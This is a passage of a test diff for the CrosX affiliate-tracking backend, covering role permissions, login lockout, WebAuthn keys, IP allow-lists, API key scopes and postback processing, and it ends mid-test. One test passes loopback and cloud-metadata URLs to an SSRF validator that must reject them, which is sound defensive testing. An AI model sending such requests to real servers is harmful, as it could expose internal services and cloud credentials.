+test('evaluateUniversalTrackerOpenEvent filters automated bots and deduplicates repeated refreshes within 30 minutes', async () => {
+  const {
+    isAutomatedOrBotUserAgent,
+    evaluateUniversalTrackerOpenEvent,
+    calculateUniversalTrackerKpis,
+  } = await import('./crosx-logic.ts');
+
+  assert.equal(isAutomatedOrBotUserAgent('WhatsApp/2.23.20.0'), true);
+  assert.equal(isAutomatedOrBotUserAgent('TelegramBot (like TwitterBot)'), true);
+  assert.equal(
+    isAutomatedOrBotUserAgent(
+      'Mozilla/5.0 (Linux; Android 14) AppleWebKit/537.36 Chrome/126.0'
+    ),
+    false
+  );
+
+  // 1. First real user visit to /track/campaign -> counted as unique open
+  const firstOpen = evaluateUniversalTrackerOpenEvent({
+    eventType: 'universal_campaign_tracker_open',
+    ipAddress: '103.21.244.14',
+    userAgent: 'Mozilla/5.0 Chrome/126.0',
+    visitorFingerprintOverride: 'fp_user_01',
+    timestamp: '2026-10-20T10:00:00Z',
+    existingEvents: [],
+  });
+  assert.equal(firstOpen.countedAsUniqueClick, true);
+  assert.equal(firstOpen.event.isBotFiltered, false);
+  assert.equal(firstOpen.event.isDuplicateWithinWindow, false);
+
+  // 2. Same user refreshes 5 minutes later -> recorded as visit, not counted as new unique click
+  const duplicateRefresh = evaluateUniversalTrackerOpenEvent({
+    eventType: 'universal_campaign_tracker_open',
+    ipAddress: '103.21.244.14',
+    userAgent: 'Mozilla/5.0 Chrome/126.0',
+    visitorFingerprintOverride: 'fp_user_01',
+    timestamp: '2026-10-20T10:05:00Z',
+    existingEvents: [firstOpen.event],
+  });
+  assert.equal(duplicateRefresh.countedAsUniqueClick, false);
+  assert.equal(duplicateRefresh.event.isDuplicateWithinWindow, true);
+
+  // 3. Same user visits 45 minutes later (> 30m window) -> counted as a new unique click
+  const laterVisit = evaluateUniversalTrackerOpenEvent({
+    eventType: 'universal_campaign_tracker_open',
+    ipAddress: '103.21.244.14',
+    userAgent: 'Mozilla/5.0 Chrome/126.0',
+    visitorFingerprintOverride: 'fp_user_01',
+    timestamp: '2026-10-20T10:45:00Z',
+    existingEvents: [firstOpen.event, duplicateRefresh.event],
+  });
+  assert.equal(laterVisit.countedAsUniqueClick, true);
+
+  // 4. WhatsApp link preview bot -> filtered out from unique clicks
+  const botPreview = evaluateUniversalTrackerOpenEvent({
+    eventType: 'universal_referral_tracker_open',
+    ipAddress: '157.240.1.1',
+    userAgent: 'WhatsApp/2.24.12 i',
+    visitorFingerprintOverride: 'fp_bot_wa',
+    timestamp: '2026-10-20T10:50:00Z',
+    existingEvents: [],
+  });
+  assert.equal(botPreview.countedAsUniqueClick, false);
+  assert.equal(botPreview.event.isBotFiltered, true);
+
+  // 5. KPI Summary aggregates strictly the 3 primary metrics
+  const kpis = calculateUniversalTrackerKpis(
+    [
+      {
+        id: 'TRK-1',
+        name: 'Active S2S',
+        campaignId: 'CMP-101',
+        offerId: 'OFR-8101',
+        campaignName: 'Campaign 101',
+        trackingMethod: 'S2S',
+        partnerSource: 'pub_1',
+        primarySubIdParam: 'x',
+        secondarySubIds: ['x1'],
+        trackingUrl: 'https://trk.crosx.in/click?offer_id=OFR-8101',
+        postbackCallbackUrl: '',
+        clicks: 10,
+        conversions: 2,
+        referralConversions: 1,
+        trackedPayoutInr: 1000,
+        avgLatencyMs: 14,
+        lastPingAt: '1m ago',
+        status: 'active',
+        createdAt: '2026-10-01',
+      },
+      {
+        id: 'TRK-2',
+        name: 'Paused Pixel',
+        campaignId: 'CMP-101',
+        offerId: 'OFR-8101',
+        campaignName: 'Campaign 101',
+        trackingMethod: 'Browser Pixel',
+        partnerSource: 'pub_2',
+        primarySubIdParam: 'x',
+        secondarySubIds: ['x1'],
+        trackingUrl: 'https://trk.crosx.in/pixel?offer_id=OFR-8101',
+        postbackCallbackUrl: '',
+        clicks: 5,
+        conversions: 0,
+        referralConversions: 0,
+        trackedPayoutInr: 0,
+        avgLatencyMs: 20,
+        lastPingAt: '5m ago',
+        status: 'paused',
+        createdAt: '2026-10-01',
+      },
+    ],
+    [firstOpen.event, duplicateRefresh.event, laterVisit.event, botPreview.event],
+    sampleCampaigns
+  );
+
+  assert.equal(kpis.universalCampaignTrackerClicks, 2);
+  assert.equal(kpis.universalCampaignTrackerTotalVisits, 3);
+  assert.equal(kpis.referralTrackerClicks, 0);
+  assert.equal(kpis.referralTrackerBotFiltered, 1);
+  assert.equal(kpis.activeTrackers, 1);
+  assert.equal(kpis.totalTrackers, 2);
+});
+
+test('Supabase 5-tier RBAC permissions and section guards enforce strict module boundaries', async () => {
+  const {
+    roleHasPermission,
+    canRoleAccessSection,
+    SUPABASE_RELATIONAL_SCHEMA_CATALOG,
+  } = await import('./auth-rbac.ts');
+
+  // 1. super_admin has full access including admins:manage
+  assert.equal(roleHasPermission('super_admin', 'admins:manage'), true);
+  assert.equal(roleHasPermission('super_admin', 'payments:execute'), true);
+  assert.equal(canRoleAccessSection('super_admin', 'campaign-create').allowed, true);
+  assert.equal(canRoleAccessSection('super_admin', 'api').allowed, true);
+
+  // 2. admin has all operational permissions except admins:manage
+  assert.equal(roleHasPermission('admin', 'admins:manage'), false);
+  assert.equal(roleHasPermission('admin', 'campaigns:write'), true);
+  assert.equal(roleHasPermission('admin', 'payments:execute'), true);
+
+  // 3. operations can manage campaigns and trackers, but cannot execute payments or manage API keys
+  assert.equal(canRoleAccessSection('operations', 'campaign-create').allowed, true);
+  assert.equal(canRoleAccessSection('operations', 'management-tracker').allowed, true);
+  assert.equal(canRoleAccessSection('operations', 'earning-payments').allowed, false);
+  assert.equal(canRoleAccessSection('operations', 'api').allowed, false);
+
+  // 4. finance can view/execute payments and revenue, but cannot create campaigns or manage postbacks
+  assert.equal(canRoleAccessSection('finance', 'earning-payments').allowed, true);
+  assert.equal(canRoleAccessSection('finance', 'earning-revenue').allowed, true);
+  assert.equal(roleHasPermission('finance', 'payments:execute'), true);
+  assert.equal(canRoleAccessSection('finance', 'campaign-create').allowed, false);
+  assert.equal(canRoleAccessSection('finance', 'postback-global').allowed, false);
+
+  // 5. read_only can view dashboards, campaigns, conversions, payments, revenue, and own profile, but zero write sections
+  assert.equal(canRoleAccessSection('read_only', 'dashboard').allowed, true);
+  assert.equal(canRoleAccessSection('read_only', 'campaign-all').allowed, true);
+  assert.equal(canRoleAccessSection('read_only', 'earning-payments').allowed, true);
+  assert.equal(canRoleAccessSection('read_only', 'profile').allowed, true);
+  assert.equal(canRoleAccessSection('read_only', 'campaign-create').allowed, false);
+  assert.equal(canRoleAccessSection('read_only', 'template-create').allowed, false);
+  assert.equal(canRoleAccessSection('read_only', 'settings').allowed, false);
+
+  // 6. Relational schema catalog covers all 8 modules (A through H) and 44 tables
+  assert.equal(SUPABASE_RELATIONAL_SCHEMA_CATALOG.length, 44);
+  const modulesPresent = new Set(
+    SUPABASE_RELATIONAL_SCHEMA_CATALOG.map((t) => t.moduleCode)
+  );
+  assert.deepEqual(
+    Array.from(modulesPresent).sort(),
+    ['A', 'B', 'C', 'D', 'E', 'F', 'G', 'H']
+  );
+});
+
+test('validateEnterprisePasswordPolicy and evaluateBruteForceAttempt enforce maximum-security login rules', async () => {
+  const {
+    validateEnterprisePasswordPolicy,
+    evaluateBruteForceAttempt,
+    MAX_LOGIN_ATTEMPTS_BEFORE_LOCKOUT,
+  } = await import('./auth-rbac.ts');
+
+  const weak = validateEnterprisePasswordPolicy('short1!');
+  assert.equal(weak.valid, false);
+  assert.equal(weak.errors.length > 0, true);
+
+  const strong = validateEnterprisePasswordPolicy('CrosX#Super2026!');
+  assert.equal(strong.valid, true);
+  assert.equal(strong.errors.length, 0);
+
+  // Brute force lockout after 5 failed attempts
+  const t0 = 1_700_000_000_000;
+  let state = undefined;
+  for (let i = 1; i < MAX_LOGIN_ATTEMPTS_BEFORE_LOCKOUT; i++) {
+    const res = evaluateBruteForceAttempt(state, false, t0 + i * 1000);
+    assert.equal(res.isLockedOut, false);
+    assert.equal(res.remainingAttempts, MAX_LOGIN_ATTEMPTS_BEFORE_LOCKOUT - i);
+    state = res.nextState;
+  }
+
+  // 5th failure locks the account for 15 minutes
+  const fifth = evaluateBruteForceAttempt(state, false, t0 + 5000);
+  assert.equal(fifth.isLockedOut, true);
+  assert.equal(fifth.remainingAttempts, 0);
+  assert.equal(fifth.lockoutRemainingSeconds, 900);
+
+  // Subsequent attempt while locked remains lockedeven if password is valid
+  const whileLocked = evaluateBruteForceAttempt(fifth.nextState, true, t0 + 10_000);
+  assert.equal(whileLocked.isLockedOut, true);
+
+  // After 15 minutes + 1s, a valid login clears the lockout
+  const afterExpiry = evaluateBruteForceAttempt(
+    fifth.nextState,
+    true,
+    t0 + 5000 + 15 * 60 * 1000 + 1000
+  );
+  assert.equal(afterExpiry.isLockedOut, false);
+  assert.equal(afterExpiry.nextState.failedAttempts, 0);
+});
+
+test('deriveDeviceIdentifier and getRecentAuthActivityLogs return the last 5 login attempts with device identifiers and timestamps', async () => {
+  const {
+    deriveDeviceIdentifier,
+    getRecentAuthActivityLogs,
+  } = await import('./auth-rbac.ts');
+
+  const fidoDevice = deriveDeviceIdentifier(
+    'Mozilla/5.0 (Macintosh; Intel Mac OS X 15_2) AppleWebKit/537.36 Chrome/131.0.0.0',
+    'fido2_passkey'
+  );
+  assert.equal(fidoDevice.deviceType, 'Hardware Key');
+  assert.equal(fidoDevice.deviceIdentifier.includes('FIDO2-KEY-9286'), true);
+
+  const winDevice = deriveDeviceIdentifier(
+    'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Edg/131.0.0.0',
+    'password_vault'
+  );
+  assert.equal(winDevice.deviceType, 'Desktop');
+  assert.equal(winDevice.deviceIdentifier.includes('Windows 11 Pro'), true);
+  assert.equal(winDevice.deviceIdentifier.includes('Edge 131'), true);
+
+  const sampleAuthAttempts = [
+    {
+      id: 'AUTH-9845',
+      email: 'admin@as.crosx.in',
+      actorName: 'Administrator (Super Admin)',
+      status: 'success' as const,
+      authMethod: 'fido2_passkey' as const,
+      deviceIdentifier: 'macOS 15.2 · Chrome 131 · FIDO2-KEY-9286',
+      deviceType: 'Hardware Key' as const,
+      ipAddress: '103.21.244.14',
+      location: 'Mumbai, IN',
+      failureReason: null,
+      timestamp: '2026-10-19T09:42:18Z',
+    },
+    {
+      id: 'AUTH-9844',
+      email: 'rohan.kapoor@crosx.io',
+      actorName: 'Rohan Kapoor (Operations)',
+      status: 'failed' as const,
+      authMethod: 'password_vault' as const,
+      deviceIdentifier: 'Windows 11 Pro · Edge 131 · DEV-CX-7412',
+      deviceType: 'Desktop' as const,
+      ipAddress: '49.36.128.91',
+      location: 'Bengaluru, IN',
+      failureReason: 'Invalid password hash',
+      timestamp: '2026-10-19T09:18:04Z',
+    },
+    {
+      id: 'AUTH-9843',
+      email: 'elena.vance@crosx.io',
+      actorName: 'Elena Vance (Super Admin)',
+      status: 'success' as const,
+      authMethod: 'password_vault' as const,
+      deviceIdentifier: 'macOS 15.2 · Safari 18 · DEV-CX-8841',
+      deviceType: 'Desktop' as const,
+      ipAddress: '103.21.244.14',
+      location: 'Mumbai, IN',
+      failureReason: null,
+      timestamp: '2026-10-19T08:51:33Z',
+    },
+    {
+      id: 'AUTH-9842',
+      email: 'unknown.ops@external-relay.net',
+      actorName: 'Unrecognized Principal',
+      status: 'failed' as const,
+      authMethod: 'password_vault' as const,
+      deviceIdentifier: 'Linux x86_64 · Firefox 132 · DEV-CX-3109',
+      deviceType: 'Desktop' as const,
+      ipAddress: '185.220.101.42',
+      location: 'Frankfurt, DE',
+      failureReason: 'Unrecognized principal',
+      timestamp: '2026-10-19T08:14:50Z',
+    },
+    {
+      id: 'AUTH-9841',
+      email: 'priya.nair@crosx.io',
+      actorName: 'Priya Nair (Finance Controller)',
+      status: 'success' as const,
+      authMethod: 'totp_mfa' as const,
+      deviceIdentifier: 'iOS 18.1 · Safari 18 · DEV-CX-4410',
+      deviceType: 'Mobile' as const,
+      ipAddress: '122.161.55.208',
+      location: 'Delhi NCR, IN',
+      failureReason: null,
+      timestamp: '2026-10-19T07:35:12Z',
+    },
+    {
+      id: 'AUTH-9840',
+      email: 'arjun.mehta@crosx.io',
+      actorName: 'Arjun Mehta (Enterprise Ops)',
+      status: 'failed' as const,
+      authMethod: 'totp_mfa' as const,
+      deviceIdentifier: 'macOS 15.2 · Chrome 131 · DEV-CX-6215',
+      deviceType: 'Desktop' as const,
+      ipAddress: '103.21.244.19',
+      location: 'Pune, IN',
+      failureReason: 'Expired TOTP',
+      timestamp: '2026-10-19T06:48:29Z',
+    },
+  ];
+
+  const last5All = getRecentAuthActivityLogs(sampleAuthAttempts, 'all', 5);
+  assert.equal(last5All.length, 5);
+  assert.equal(last5All[0].id, 'AUTH-9845');
+  assert.equal(
+    last5All.every((item) => Boolean(item.deviceIdentifier && item.timestamp)),
+    true
+  );
+
+  const onlyFailed = getRecentAuthActivityLogs(
+    sampleAuthAttempts,
+    'failed',
+    5
+  );
+  assert.equal(onlyFailed.length > 0, true);
+  assert.equal(
+    onlyFailed.every((item) => item.status === 'failed'),
+    true
+  );
+});
+
+test('getBiometricAuditLogsForAdmin and summarizeBiometricAuditLogs filter passkey and hardware security key events for the current admin user and verify signature counter monotonicity', async () => {
+  const {
+    getBiometricAuditLogsForAdmin,
+    summarizeBiometricAuditLogs,
+  } = await import('./auth-rbac.ts');
+
+  const sampleBiometricLogs = [
+    {
+      id: 'BIO-9942',
+      email: 'admin@crosx.io',
+      actorName: 'Administrator (Operations Administrator)',
+      credentialType: 'Touch ID Secure Enclave' as const,
+      authenticatorAttachment: 'platform' as const,
+      credentialId: 'cred_fido2_9286_a4f9',
+      aaguid: 'fbfc3007-154e-4ecc-8c0b-6e020557d7bd',
+      status: 'verified' as const,
+      userVerification: 'uv_required (Biometric Match)' as const,
+      signCount: 42,
+      deviceIdentifier: 'macOS 15.2 · Chrome 131 · FIDO2-KEY-9286',
+      ipAddress: '103.21.244.14',
+      location: 'Mumbai, IN',
+      rpId: 'crosx.io',
+      failureReason: null,
+      timestamp: '2026-10-19T09:42:18Z',
+    },
+    {
+      id: 'BIO-9939',
+      email: 'admin@crosx.io',
+      actorName: 'Administrator (Operations Administrator)',
+      credentialType: 'YubiKey 5C NFC' as const,
+      authenticatorAttachment: 'cross-platform' as const,
+      credentialId: 'cred_yk5c_7712_b81e',
+      aaguid: '2fc0579f-8113-47ea-b116-bb5a8db9202a',
+      status: 'verified' as const,
+      userVerification: 'pin_verified (Hardware FIDO2 PIN)' as const,
+      signCount: 19,
+      deviceIdentifier: 'macOS 15.2 · Chrome 131 · YUBIKEY-5C-7712',
+      ipAddress: '103.21.244.14',
+      location: 'Mumbai, IN',
+      rpId: 'crosx.io',
+      failureReason: null,
+      timestamp: '2026-10-19T08:15:44Z',
+    },
+    {
+      id: 'BIO-9935',
+      email: 'admin@crosx.io',
+      actorName: 'Administrator (Operations Administrator)',
+      credentialType: 'Titan Security Key' as const,
+      authenticatorAttachment: 'cross-platform' as const,
+      credentialId: 'cred_titan_3104_c90d',
+      aaguid: '42b4fb4a-2866-43b2-9bf7-6c6669c2e5d3',
+      status: 'failed' as const,
+      userVerification: 'uv_failed (Assertion Rejected)' as const,
+      signCount: 7,
+      deviceIdentifier: 'Linux x86_64 · Chrome 131 · TITAN-USB-3104',
+      ipAddress: '103.21.244.19',
+      location: 'Pune, IN',
+      rpId: 'crosx.io',
+      failureReason: 'Hardware key touch presence timed out',
+      timestamp: '2026-10-18T21:12:09Z',
+    },
+    {
+      id: 'BIO-9931',
+      email: 'admin@crosx.io',
+      actorName: 'Administrator (Operations Administrator)',
+      credentialType: 'FIDO2 Passkey' as const,
+      authenticatorAttachment: 'platform' as const,
+      credentialId: 'cred_fido2_9286_a4f9',
+      aaguid: 'fbfc3007-154e-4ecc-8c0b-6e020557d7bd',
+      status: 'verified' as const,
+      userVerification: 'uv_required (Biometric Match)' as const,
+      signCount: 41,
+      deviceIdentifier: 'macOS 15.2 · Chrome 131 · FIDO2-KEY-9286',
+      ipAddress: '103.21.244.14',
+      location: 'Mumbai, IN',
+      rpId: 'crosx.io',
+      failureReason: null,
+      timestamp: '2026-10-18T17:30:52Z',
+    },
+    {
+      id: 'BIO-9927',
+      email: 'admin@crosx.io',
+      actorName: 'Administrator (Operations Administrator)',
+      credentialType: 'YubiKey 5C NFC' as const,
+      authenticatorAttachment: 'cross-platform' as const,
+      credentialId: 'cred_yk5c_7712_b81e',
+      aaguid: '2fc0579f-8113-47ea-b116-bb5a8db9202a',
+      status: 'verified' as const,
+      userVerification: 'pin_verified (Hardware FIDO2 PIN)' as const,
+      signCount: 18,
+      deviceIdentifier: 'macOS 15.2 · Safari 18 · YUBIKEY-5C-7712',
+      ipAddress: '103.21.244.14',
+      location: 'Mumbai, IN',
+      rpId: 'crosx.io',
+      failureReason: null,
+      timestamp: '2026-10-18T11:04:25Z',
+    },
+  ];
+
+  const allAdminLogs = getBiometricAuditLogsForAdmin(
+    sampleBiometricLogs,
+    [],
+    'admin@crosx.io',
+    'all'
+  );
+  assert.equal(allAdminLogs.length, 5);
+  assert.equal(allAdminLogs[0].id, 'BIO-9942');
+
+  const platformOnly = getBiometricAuditLogsForAdmin(
+    sampleBiometricLogs,
+    [],
+    'admin@crosx.io',
+    'platform'
+  );
+  assert.equal(platformOnly.length, 2);
+  assert.equal(
+    platformOnly.every((e) => e.authenticatorAttachment === 'platform'),
+    true
+  );
+
+  const hardwareOnly = getBiometricAuditLogsForAdmin(
+    sampleBiometricLogs,
+    [],
+    'admin@crosx.io',
+    'cross-platform'
+  );
+  assert.equal(hardwareOnly.length, 3);
+  assert.equal(
+    hardwareOnly.every((e) => e.authenticatorAttachment === 'cross-platform'),
+    true
+  );
+
+  const failedOnly = getBiometricAuditLogsForAdmin(
+    sampleBiometricLogs,
+    [],
+    'admin@crosx.io',
+    'failed'
+  );
+  assert.equal(failedOnly.length, 1);
+  assert.equal(failedOnly[0].id, 'BIO-9935');
+
+  const summary = summarizeBiometricAuditLogs(allAdminLogs);
+  assert.equal(summary.totalEvents, 5);
+  assert.equal(summary.verifiedCount, 4);
+  assert.equal(summary.failedCount, 1);
+  assert.equal(summary.platformPasskeyCount, 2);
+  assert.equal(summary.hardwareKeyCount, 3);
+  assert.equal(summary.cloneAnomalyDetected, false);
+});
+
+test('buildWebAuthnCreationChallenge and getRegisteredSecurityKeysForAdmin validate WebAuthn creation parameters and filter keys for the current admin', async () => {
+  const {
+    buildWebAuthnCreationChallenge,
+    getRegisteredSecurityKeysForAdmin,
+  } = await import('./auth-rbac.ts');
+
+  const sampleKeys = [
+    {
+      id: 'KEY-FIDO-901',
+      email: 'admin@crosx.io',
+      keyNickname: 'YubiKey 5C NFC · Primary Operations Vault',
+      credentialType: 'YubiKey 5C NFC' as const,
+      authenticatorAttachment: 'cross-platform' as const,
+      credentialId: 'cred_yk5c_7712_b81e',
+      aaguid: '2fc0579f-8113-47ea-b116-bb5a8db9202a',
+      transports: ['usb' as const, 'nfc' as const],
+      attestationFormat: 'packed' as const,
+      publicKeyFingerprint: 'SHA256:9f:4a:1c:88:e2:7b:04:d1:53:a9:20:c4',
+      signCount: 19,
+      status: 'active' as const,
+      registeredAt: '2026-09-12T10:00:00Z',
+      lastUsedAt: '2026-10-19T08:15:44Z',
+    },
+    {
+      id: 'KEY-FIDO-902',
+      email: 'admin@crosx.io',
+      keyNickname: 'MacBook Pro Touch ID · Secure Enclave',
+      credentialType: 'Touch ID Secure Enclave' as const,
+      authenticatorAttachment: 'platform' as const,
+      credentialId: 'cred_fido2_9286_a4f9',
+      aaguid: 'fbfc3007-154e-4ecc-8c0b-6e020557d7bd',
+      transports: ['internal' as const],
+      attestationFormat: 'apple' as const,
+      publicKeyFingerprint: 'SHA256:3e:71:b0:5c:94:12:8a:f6:0d:29:e1:77',
+      signCount: 42,
+      status: 'active' as const,
+      registeredAt: '2026-08-04T14:20:00Z',
+      lastUsedAt: '2026-10-19T09:42:18Z',
+    },
+  ];
+
+  const adminKeys = getRegisteredSecurityKeysForAdmin(
+    sampleKeys,
+    'admin@crosx.io'
+  );
+  assert.equal(adminKeys.length, 2);
+  assert.equal(adminKeys[0].id, 'KEY-FIDO-901');
+
+  const invalidShort = buildWebAuthnCreationChallenge({
+    email: 'admin@as.crosx.in',
+    fullName: 'Administrator',
+    keyNickname: 'ab',
+    credentialType: 'YubiKey 5C NFC',
+    authenticatorAttachment: 'cross-platform',
+  });
+  assert.equal(invalidShort.valid, false);
+  assert.equal(Boolean(invalidShort.error), true);
+
+  const validYubi = buildWebAuthnCreationChallenge({
+    email: 'admin@as.crosx.in',
+    fullName: 'Administrator',
+    keyNickname: 'Primary Vault YubiKey 5C NFC',
+    credentialType: 'YubiKey 5C NFC',
+    authenticatorAttachment: 'cross-platform',
+    rpId: 'admin.as.crosx.in',
+    seedSuffix: 'a1b2',
+  });
+  assert.equal(validYubi.valid, true);
+  assert.equal(validYubi.rpId, 'admin.as.crosx.in');
+  assert.deepEqual(validYubi.transports, ['usb', 'nfc']);
+  assert.equal(validYubi.credentialId.startsWith('cred_yk5c_'), true);
+  assert.equal(validYubi.publicKeyFingerprint.startsWith('SHA256:'), true);
+});
+
+test('validateProfileAvatarUpload and buildPresetAvatarSvgDataUrl validate Profile DP uploads and generate crisp SVG emblem avatars', async () => {
+  const {
+    validateProfileAvatarUpload,
+    buildPresetAvatarSvgDataUrl,
+  } = await import('./auth-rbac.ts');
+
+  const presetSvgUrl = buildPresetAvatarSvgDataUrl('Administrator', 'crimson');
+  assert.equal(presetSvgUrl.startsWith('data:image/svg+xml;base64,'), true);
+
+  const validDp = validateProfileAvatarUpload({
+    dataUrl: presetSvgUrl,
+    mimeType: 'image/svg+xml',
+  });
+  assert.equal(validDp.valid, true);
+  assert.equal(validDp.mimeType, 'image/svg+xml');
+
+  const invalidDp = validateProfileAvatarUpload({
+    dataUrl: 'https://invalid-url.example/not-a-data-url.png',
+  });
+  assert.equal(invalidDp.valid, false);
+  assert.equal(Boolean(invalidDp.error), true);
+});
+
+test('backend-tracking-engine enforces CIDR IP whitelist matching, SSRF callback URL guard, and API key scope verification', async () => {
+  const {
+    isIpMatchingCidrOrExact,
+    verifyPostbackIpWhitelist,
+    validateSafeOutboundCallbackUrl,
+    verifyProvisionedApiKey,
+    applyBackendStoreAction,
+  } = await import('./backend-tracking-engine.ts');
+
+  applyBackendStoreAction('reset_store', {});
+
+  assert.equal(isIpMatchingCidrOrExact('185.220.101.42', '185.220.101.0/24'), true);
+  assert.equal(isIpMatchingCidrOrExact('185.220.102.10', '185.220.101.0/24'), false);
+  assert.equal(isIpMatchingCidrOrExact('34.102.136.180', '34.102.136.180/32'), true);
+
+  applyBackendStoreAction('add_ip_whitelist', {
+    id: 'IP-102',
+    ipAddress: '185.220.101.0/24',
+    description: 'Attribution Webhook Cluster',
+    environment: 'Production',
+    status: 'active',
+    addedDate: '2026-10-19',
+  });
+
+  const allowedIp = verifyPostbackIpWhitelist('185.220.101.42');
+  assert.equal(allowedIp.allowed, true);
+  assert.equal(allowedIp.matchedCidr, '185.220.101.0/24');
+
+  const deniedIp = verifyPostbackIpWhitelist('203.0.113.99');
+  assert.equal(deniedIp.allowed, false);
+
+  const safeCallback = validateSafeOutboundCallbackUrl('https://callbacks.partner-network.example/postback');
+  assert.equal(safeCallback.valid, true);
+
+  const ssrfLoopback = validateSafeOutboundCallbackUrl('http://127.0.0.1:8080/internal');
+  assert.equal(ssrfLoopback.valid, false);
+
+  const ssrfMetadata = validateSafeOutboundCallbackUrl('http://169.254.169.254/latest/meta-data/');
+  assert.equal(ssrfMetadata.valid, false);
+
+  applyBackendStoreAction('register_api_key', {
+    record: {
+      id: 'KEY-901',
+      name: 'Production Ingest Key',
+      prefix: 'cx_live_98a7',
+      maskedKey: 'cx_live_98a7••••dcba',
+      environment: 'live',
+      scopes: ['campaigns:read', 'clicks:write', 'conversions:write', 'postbacks:trigger'],
+      status: 'active',
+      createdAt: '2026-10-19',
+      lastUsed: 'Never',
+    },
+    rawSecret: 'cx_live_98a7b6c5d4e3f2a10987654321fedcba',
+  });
+
+  applyBackendStoreAction('register_api_key', {
+    record: {
+      id: 'KEY-902',
+      name: 'Read-Only Key',
+      prefix: 'cx_test_1122',
+      maskedKey: 'cx_test_1122••••eeff',
+      environment: 'sandbox',
+      scopes: ['campaigns:read', 'reports:read'],
+      status: 'active',
+      createdAt: '2026-10-19',
+      lastUsed: 'Never',
+    },
+    rawSecret: 'cx_test_11223344556677889900aabbccddeeff',
+  });
+
+  const validKey = verifyProvisionedApiKey(
+    'Bearer cx_live_98a7b6c5d4e3f2a10987654321fedcba',
+    'campaigns:read'
+  );
+  assert.equal(validKey.valid, true);
+  assert.equal(validKey.keyRecord?.id, 'KEY-901');
+
+  const insufficientScope = verifyProvisionedApiKey(
+    'Bearer cx_test_11223344556677889900aabbccddeeff',
+    'conversions:write'
+  );
+  assert.equal(insufficientScope.valid, false);
+
+  applyBackendStoreAction('reset_store', {});
+});
+
+test('backend-tracking-engine processes click ingestion, submission intake, referral registration, and S2S postback conversion confirmation', async () => {
+  const {
+    processTrackingClickIngestion,
+    processTrackingSubmissionIntake,
+    processReferralRegistration,
+    processTrackingPostbackIngestion,
+    applyBackendStoreAction,
+    getBackendStore,
+  } = await import('./backend-tracking-engine.ts');
+  const { DEFAULT_ADVANCED_OPTIONS } = await import('./crosx-logic.ts');
+
+  applyBackendStoreAction('reset_store', {});
+  applyBackendStoreAction('add_ip_whitelist', {
+    id: 'IP-102',
+    ipAddress: '185.220.101.0/24',
+    description: 'Attribution Webhook Cluster',
+    environment: 'Production',
+    status: 'active',
+    addedDate: '2026-10-19',
+  });
+  applyBackendStoreAction('add_campaign', {
+    id: 'CMP-8492',
+    offerId: 'OFR-8492',
+    name: 'Vanguard NeoBank Premier Card',
+    brand: 'Vanguard Financial',
+    category: 'Fintech',
+    description: 'Instant Video KYC & Credit Card Activation',
+    status: 'active',
+    startDate: '2026-09-01',
+    endDate: '2026-12-31',
+    totalCap: 10000,
+    unlimitedCap: false,
+    logoAsset: null,
+    trackingMethod: 'S2S',
+    trackingUrl: 'https://trk.crosx.internal/v2/s2s/click?offer_id=OFR-8492&c={c}&x={x}&event={event}',
+    clickTrackingEnabled: true,
+    conversionTrackingEnabled: true,
+    attributionWindowDays: 30,
+    attributionModel: 'last_touch',
+    conversionEvents: [
+      {
+        id: 'evt_vanguard_kyc',
+        name: 'Video KYC Approved',
+        identifier: 'kyc_approved',
+        description: 'Video KYC completed',
+        active: true,
+        payoutMappingInr: 5712,
+      },
+    ],
+    eventAlerts: [],
+    templateId: 'TPL-401',
+    payoutType: 'CPA',
+    advertiserPayout: 7728,
+    payoutAmount: 5712,
+    referralPayout: 420,
+    currency: 'INR',
+    exchangeRateToInr: 1,
+    payableEventId: 'kyc_approved',
+    conversionCondition: 'Video KYC Approved',
+    dailyCap: 800,
+    advancedOptions: {
+      ...DEFAULT_ADVANCED_OPTIONS,
+      referralFeaturesEnabled: true,
+      referralLinkedEventId: 'kyc_approved',
+    },
+    clicks: 0,
+    conversions: 0,
+    revenue: 0,
+    payoutTotal: 0,
+    createdAt: '2026-10-19',
+  });
+
+  const clickRes = processTrackingClickIngestion({
+    campaignId: 'CMP-8492',
+    upiId: 'engine.tester@okaxis',
+    subId: 'SUB-ENGINE-01',
+    ip: '185.220.101.55',
+    userAgent: 'CrosX-Test/2.0',
+  });
+  assert.equal(clickRes.ok, true);
+  assert.equal(clickRes.statusCode, 200);
+  assert.equal(Boolean(clickRes.click?.clickId), true);
+
+  const subRes = processTrackingSubmissionIntake({
+    campaignId: 'CMP-8492',
+    userName: 'Engine Tester',
+    mobileNumber: '+91 98111 22333',
+    upiId: 'engine.tester@okaxis',
+    subId: 'SUB-ENGINE-01',
+    clickId: clickRes.click?.clickId,
+    ipAddress: '185.220.101.55',
+    userAgent: 'CrosX-Test/2.0',
+  });
+  assert.equal(subRes.ok, true);
+  assert.equal(subRes.submission?.status, 'pending');
+
+  const selfRefBlocked = processReferralRegistration({
+    campaignId: 'CMP-8492',
+    referrerUpi: 'engine.tester@okaxis',
+    referredUpi: 'ENGINE.TESTER@okaxis',
+  });
+  assert.equal(selfRefBlocked.ok, false);
+  assert.equal(selfRefBlocked.statusCode, 422);
+
+  const validRef = processReferralRegistration({
+    campaignId: 'CMP-8492',
+    referrerUpi: 'referrer.partner@hdfcbank',
+    referredUpi: 'engine.tester@okaxis',
+    referredUser: 'Engine Tester',
+  });
+  assert.equal(validRef.ok, true);
+  assert.equal(validRef.referral?.status, 'pending');
+
+  const postbackRes = processTrackingPostbackIngestion({
+    protocol: 'S2S',
+    mode: 'production',
+    clickId: clickRes.click?.clickId,
+    campaignId: 'CMP-8492',
+    offerId: 'OFR-8492',
+    event: 'kyc_approved',
+    payout: 5712,
+    status: 'approved',
+    txnId: `TXN-ENGINE-${Date.now()}`,
+    upiId: 'engine.tester@okaxis',
+    subId: 'SUB-ENGINE-01',
+    ip: '185.220.101.55',
+    enforceIpWhitelist: true,
+  });
+
+  assert.equal(postbackRes.ok, true);
+  assert.equal(postbackRes.statusCode, 200);
+  assert.equal(postbackRes.conversion?.status, 'approved');
+  assert.equal(postbackRes.matchedSubmissionId, subRes.submission?.id);
+  assert.equal(postbackRes.unlockedReferralId, validRef.referral?.id);
+
+  const store = getBackendStore();
+  const updatedSub = store.submissions.find((s) => s.id === subRes.submission?.id);
+  const updatedRef = store.referrals.find((r) => r.id === validRef.referral?.id);
+  assert.equal(updatedSub?.status, 'verified');
+  assert.equal(updatedRef?.conversionCompleted, true);
+  assert.equal(updatedRef?.status, 'approved');
+
+  // Reset backend store back to clean empty production state after test
+  applyBackendStoreAction('reset_store', {});
